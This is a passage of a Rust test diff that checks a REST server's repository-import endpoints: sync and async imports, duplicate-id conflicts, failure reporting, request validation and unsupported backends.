+            serde_json::from_slice(&bytes).unwrap_or(Value::Null),
+        )
+    }
+
+    async fn wait_for_state<S: Clone + Send + Sync + 'static>(
+        app: &Router<S>,
+        state: &S,
+        repo: &str,
+        token: &str,
+        want: &str,
+    ) -> Value {
+        for _ in 0..1_000 {
+            let uri = format!("/v1/repos/{repo}/import-status");
+            let (status, body) = send(app, state, "GET", &uri, token, None).await;
+            assert_eq!(status, StatusCode::OK, "{body}");
+            if body["import"]["state"] == want {
+                return body;
+            }
+            tokio::time::sleep(Duration::from_millis(10)).await;
+        }
+        panic!("import of `{repo}` never reached `{want}`");
+    }
+
+    #[tokio::test]
+    async fn sync_import_returns_counts_and_records_status() {
+        let root = roots("sync");
+        let fake = ImportFake::new(true);
+        let app = router::<ImportFake>();
+        let payload = import_body("gamma", &root, "ok", "import");
+        let (status, body) = send(
+            &app,
+            &fake,
+            "POST",
+            "/v1/repos",
+            "admin-tok",
+            Some(&payload),
+        )
+        .await;
+        assert_eq!(status, StatusCode::CREATED, "{body}");
+        assert_eq!(body["imported"], json!(true));
+        assert_eq!(body["symbols"], json!(7));
+        assert_eq!(body["containers"], json!(3));
+        assert_eq!(body["commit_id"], json!("c_root_gamma"));
+        assert_eq!(body["status_url"], json!("/v1/repos/gamma/import-status"));
+        assert!(fake.registered("gamma"));
+
+        // Re-importing (any ASCII case) a registered repo is a conflict before any import runs.
+        for dup in ["gamma", "GAMMA"] {
+            let payload = import_body(dup, &root, "ok", "import");
+            let (status, body) = send(
+                &app,
+                &fake,
+                "POST",
+                "/v1/repos",
+                "admin-tok",
+                Some(&payload),
+            )
+            .await;
+            assert_eq!(status, StatusCode::CONFLICT, "{dup}: {body}");
+        }
+        assert!(fake.tracker.as_ref().unwrap().status("GAMMA").is_none());
+
+        let (status, body) = send(
+            &app,
+            &fake,
+            "GET",
+            "/v1/repos/gamma/import-status",
+            "reader-tok",
+            None,
+        )
+        .await;
+        assert_eq!(status, StatusCode::OK, "{body}");
+        assert_eq!(body["import"]["state"], json!("succeeded"));
+        assert_eq!(body["import"]["symbols"], json!(7));
+        assert_eq!(body["import"]["commit_id"], json!("c_root_gamma"));
+
+        let (status, body) = send(
+            &app,
+            &fake,
+            "GET",
+            "/v1/repos/never/import-status",
+            "reader-tok",
+            None,
+        )
+        .await;
+        assert_eq!(status, StatusCode::NOT_FOUND, "{body}");
+    }
+
+    #[tokio::test]
+    async fn failed_import_is_reported_and_never_registered() {
+        let root = roots("failed");
+        let fake = ImportFake::new(true);
+        let app = router::<ImportFake>();
+        let payload = import_body("bad", &root, "broken", "import");
+        let (status, body) = send(
+            &app,
+            &fake,
+            "POST",
+            "/v1/repos",
+            "admin-tok",
+            Some(&payload),
+        )
+        .await;
+        assert_eq!(status, StatusCode::UNPROCESSABLE_ENTITY, "{body}");
+        assert_eq!(body["error"]["code"], json!("import_failed"));
+        assert!(!fake.registered("bad"));
+        let (_, body) = send(
+            &app,
+            &fake,
+            "GET",
+            "/v1/repos/bad/import-status",
+            "admin-tok",
+            None,
+        )
+        .await;
+        assert_eq!(body["import"]["state"], json!("failed"));
+        assert!(body["import"]["error"].as_str().unwrap().contains("broken"));
+        assert!(body["import"].get("commit_id").is_none());
+
+        // Bad requests are refused before any import is tracked.
+        let ok_root = root.join("ok");
+        let missing_root = root.join("missing");
+        for (token, payload, want) in [
+            (
+                "admin-tok",
+                json!({ "repo_id": "x", "import": true }),
+                StatusCode::BAD_REQUEST,
+            ),
+            (
+                "admin-tok",
+                json!({ "repo_id": "x", "repo_root": "relative/dir", "import": true }),
+                StatusCode::BAD_REQUEST,
+            ),
+            (
+                "admin-tok",
+                json!({ "repo_id": "x", "repo_root": missing_root, "async_import": true }),
+                StatusCode::BAD_REQUEST,
+            ),
+            (
+                "admin-tok",
+                json!({ "repo_id": "x", "repo_root": ok_root, "import": "yes" }),
+                StatusCode::BAD_REQUEST,
+            ),
+            (
+                "reader-tok",
+                json!({ "repo_id": "x", "repo_root": ok_root, "import": true }),
+                StatusCode::FORBIDDEN,
+            ),
+        ] {
+            let payload = payload.to_string();
+            let (status, body) =
+                send(&app, &fake, "POST", "/v1/repos", token, Some(&payload)).await;
+            assert_eq!(status, want, "{payload}: {body}");
+        }
+        let (status, _) = send(
+            &app,
+            &fake,
+            "GET",
+            "/v1/repos/x/import-status",
+            "admin-tok",
+            None,
+        )
+        .await;
+        assert_eq!(status, StatusCode::NOT_FOUND);
+    }
+
+    #[tokio::test]
+    async fn async_import_answers_202_and_never_blocks_other_repos() {
+        let root = roots("async");
+        let fake = ImportFake::new(true);
+        let app = router::<ImportFake>();
+        let payload = import_body("big", &root, "slow", "async_import");
+        let (status, body) = send(
+            &app,
+            &fake,
+            "POST",
+            "/v1/repos",
+            "admin-tok",
+            Some(&payload),
+        )
+        .await;
+        assert_eq!(status, StatusCode::ACCEPTED, "{body}");
+        assert_eq!(body["imported"], json!(false));
+        assert_eq!(body["state"], json!("running"));
+        assert_eq!(body["status_url"], json!("/v1/repos/big/import-status"));
+
+        let body = wait_for_state(&app, &fake, "big", "reader-tok", "running").await;
+        assert!(body["import"].get("finished_at_ms").is_none());
+        assert!(!fake.registered("big"), "not registered while importing");
+
+        // Other repos keep serving while the import is parked on the blocking pool.
+        let (status, body) = send(
+            &app,
+            &fake,
+            "GET",
+            "/v1/repos/alpha/head",
+            "reader-tok",
+            None,
+        )
+        .await;
+        assert_eq!(status, StatusCode::OK, "{body}");
+        assert_eq!(body["result"]["repo"], json!("alpha"));
+
+        // The running import owns the id: a second import or plain register is refused.
+        for payload in [
+            import_body("big", &root, "ok", "import"),
+            import_body("big", &root, "ok", "async_import"),
+            json!({ "repo_id": "big" }).to_string(),
+        ] {
+            let (status, body) = send(
+                &app,
+                &fake,
+                "POST",
+                "/v1/repos",
+                "admin-tok",
+                Some(&payload),
+            )
+            .await;
+            assert_eq!(status, StatusCode::CONFLICT, "{payload}: {body}");
+        }
+
+        fake.release();
+        let body = wait_for_state(&app, &fake, "big", "reader-tok", "succeeded").await;
+        assert_eq!(body["import"]["symbols"], json!(7));
+        assert_eq!(body["import"]["containers"], json!(3));
+        assert_eq!(body["import"]["commit_id"], json!("c_root_big"));
+        assert!(body["import"]["finished_at_ms"].is_u64());
+        assert!(fake.registered("big"));
+    }
+
+    #[tokio::test]
+    async fn backends_without_import_support_answer_501() {
+        let root = roots("unsupported");
+        let fake = ImportFake::new(false);
+        let app = router::<ImportFake>();
+        let payload = import_body("g", &root, "ok", "import");
+        let (status, body) = send(
+            &app,
+            &fake,
+            "POST",
+            "/v1/repos",
+            "admin-tok",
+            Some(&payload),
+        )
+        .await;
+        assert_eq!(status, StatusCode::NOT_IMPLEMENTED, "{body}");
+        assert!(!fake.registered("g"));
+        let (status, _) = send(
+            &app,
+            &fake,
+            "GET",
+            "/v1/repos/g/import-status",
+            "admin-tok",
+            None,
+        )
+        .await;
+        assert_eq!(status, StatusCode::NOT_IMPLEMENTED);
+        // Plain registration is unaffected.
+        let (status, _) = send(
+            &app,
+            &fake,
+            "POST",
+            "/v1/repos",
+            "admin-tok",
+            Some(r#"{"repo_id":"g"}"#),
+        )
+        .await;
+        assert_eq!(status, StatusCode::CREATED);
+    }
+
+    /// Real `AppState` whose registry imports with the builtin config adapter, an admin token, a
+    /// source tree holding two config files and a tree `bad/` the adapter cannot list.
+    #[cfg(unix)]
+    fn real_state(name: &str) -> (AppState, String, PathBuf, PathBuf) {
+        use std::os::unix::fs::PermissionsExt;
+        let dir = std::env::temp_dir()
+            .join("sace-rest-import-tests")
+            .join(format!("{name}-{}", std::process::id()));
+        let locked = dir.join("bad").join("locked");
+        if locked.exists() {
+            std::fs::set_permissions(&locked, std::fs::Permissions::from_mode(0o755)).unwrap();
+        }
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&locked).unwrap();
+        std::fs::set_permissions(&locked, std::fs::Permissions::from_mode(0o000)).unwrap();
+        let src = dir.join("src");
+        std::fs::create_dir_all(&src).unwrap();
+        std::fs::write(src.join("app.toml"), "[server]\nport = 8080\n").unwrap();
+        std::fs::write(src.join("settings.json"), "{\"debug\": true}\n").unwrap();
+        let clock: Arc<dyn sace_engine::Clock> =
+            Arc::new(sace_engine::SimClock::new(1_700_000_000_000));
+        let mut config = crate::registry::RegistryConfig::new(dir.join("data"));
+        config.default_adapters = vec![("config".to_string(), vec!["builtin".to_string()])];
+        let registry = crate::registry::RepoRegistry::open(config, clock).unwrap();
+        let state = AppState::new(
+            crate::ServerConfig::default(),
+            Arc::new(crate::auth::TokenStore::new()),
+            Arc::new(registry),
+            Arc::new(crate::metrics::ServerMetrics::new()),
+        );
+        let token = state
+            .auth
+            .mint_token("admin", Role::Admin, vec!["*".to_string()])
+            .unwrap()
+            .token;
+        (state, token, src, dir.join("bad"))
+    }
+
+    #[cfg(unix)]
+    #[tokio::test]
+    async fn app_state_imports_sync_and_async_and_fails_closed() {
+        let (state, token, src, bad) = real_state("real");
+        let app = routes();
+        let payload = json!({ "repo_id": "cfg", "repo_root": src, "import": true }).to_string();
+        let (status, body) = send(&app, &state, "POST", "/v1/repos", &token, Some(&payload)).await;
+        assert_eq!(status, StatusCode::CREATED, "{body}");
+        assert_eq!(body["containers"], json!(2));
+        assert!(body["symbols"].as_u64().unwrap() >= 2, "{body}");
+        let commit_id = body["commit_id"].as_str().unwrap().to_string();
+        let (status, body) = send(&app, &state, "GET", "/v1/repos/cfg/head", &token, None).await;
+        assert_eq!(status, StatusCode::OK, "{body}");
+        assert!(body.to_string().contains(&commit_id), "{body}");
+
+        // Re-importing a registered repo is a conflict, never a second root commit.
+        let (status, body) = send(&app, &state, "POST", "/v1/repos", &token, Some(&payload)).await;
+        assert_eq!(status, StatusCode::CONFLICT, "{body}");
+
+        let payload =
+            json!({ "repo_id": "cfg2", "repo_root": src, "async_import": true }).to_string();
+        let (status, body) = send(&app, &state, "POST", "/v1/repos", &token, Some(&payload)).await;
+        assert_eq!(status, StatusCode::ACCEPTED, "{body}");
+        let body = wait_for_state(&app, &state, "cfg2", &token, "succeeded").await;
+        assert_eq!(body["import"]["containers"], json!(2));
+        assert!(state.registry.get_entry("cfg2").is_some());
+
+        // A failing async import ends `failed`, unregistered and with no DB left behind.
+        let payload =
+            json!({ "repo_id": "gone", "repo_root": bad, "async_import": true }).to_string();
+        let (status, body) = send(&app, &state, "POST", "/v1/repos", &token, Some(&payload)).await;
+        assert_eq!(status, StatusCode::ACCEPTED, "{body}");
+        let body = wait_for_state(&app, &state, "gone", &token, "failed").await;
+        assert!(
+            body["import"]["error"].as_str().unwrap().contains("locked"),
+            "{body}"
+        );
+        assert!(state.registry.get_entry("gone").is_none());
+        assert!(!state.registry.db_path_for("gone").unwrap().exists());
+        let (status, _) = send(&app, &state, "GET", "/v1/repos", &token, None).await;
+        assert_eq!(status, StatusCode::OK);
+
+        // The synchronous path maps the adapter failure to 422.
+        let payload = json!({ "repo_id": "gone", "repo_root": bad, "import": true }).to_string();
+        let (status, body) = send(&app, &state, "POST", "/v1/repos", &token, Some(&payload)).await;
+        assert_eq!(status, StatusCode::UNPROCESSABLE_ENTITY, "{body}");
+        assert_eq!(body["error"]["code"], json!("import_failed"));
+        assert!(state.registry.get_entry("gone").is_none());
+        assert!(!state.registry.db_path_for("gone").unwrap().exists());
+        // A root that does not exist is rejected up front (400), never tracked.
+        let payload =
+            json!({ "repo_id": "nope", "repo_root": src.join("missing"), "async_import": true })
+                .to_string();
+        let (status, body) = send(&app, &state, "POST", "/v1/repos", &token, Some(&payload)).await;
+        assert_eq!(status, StatusCode::BAD_REQUEST, "{body}");
+        assert!(state.imports.status("nope").is_none());
     }
 }
